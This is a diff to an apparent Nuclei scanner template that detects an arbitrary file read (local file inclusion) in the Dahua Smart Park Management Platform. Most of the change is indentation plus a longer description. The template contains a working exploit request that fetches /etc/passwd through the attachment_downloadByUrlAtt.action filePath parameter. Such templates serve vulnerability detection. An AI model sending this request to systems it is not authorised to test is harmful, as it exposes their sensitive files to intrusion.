@@ -4,10 +4,10 @@ info:
   name: Dahua Smart Park Management Platform - Arbitary File Read
   author: DhiyaneshDk
   severity: high
-  description: Dahua Smart Park Management Platform is vulnerable to Local File Inclusion.
+  description: The Dahua Smart Park Management Platform has a Local File Inclusion vulnerability, allowing unauthorized access to system files. This could expose sensitive data. The IT team should apply security updates or consult the vendor.
   reference:
-    - https://mp.weixin.qq.com/s/uRhVl2XC5fTNKO8eDFFebA
-    - https://github.com/Vme18000yuan/FreePOC/blob/master/poc/pocsuite/dahua_zhyq_attachment_fileread.py
+  - https://mp.weixin.qq.com/s/uRhVl2XC5fTNKO8eDFFebA
+  - https://github.com/Vme18000yuan/FreePOC/blob/master/poc/pocsuite/dahua_zhyq_attachment_fileread.py
   metadata:
     verified: true
     max-request: 1
@@ -15,22 +15,22 @@ info:
   tags: lfi,dahua,wpms,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/portal/itc/attachment_downloadByUrlAtt.action?filePath=file:/etc/passwd"
+- method: GET
+  path:
+  - "{{BaseURL}}/portal/itc/attachment_downloadByUrlAtt.action?filePath=file:/etc/passwd"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: header
-        words:
-          - filename=passwd
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    words:
+    - filename=passwd
 
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 490a004630440220198d6d46010fbe3377efa3e10399986707a58b88574b18e3624e758586d821f302203d3a8d98d05ea10fa477719b9e76e4af0bfcd8f39c0c7146ce8ba66de5cd0af7:922c64590222798bb761d5b6d8e72950
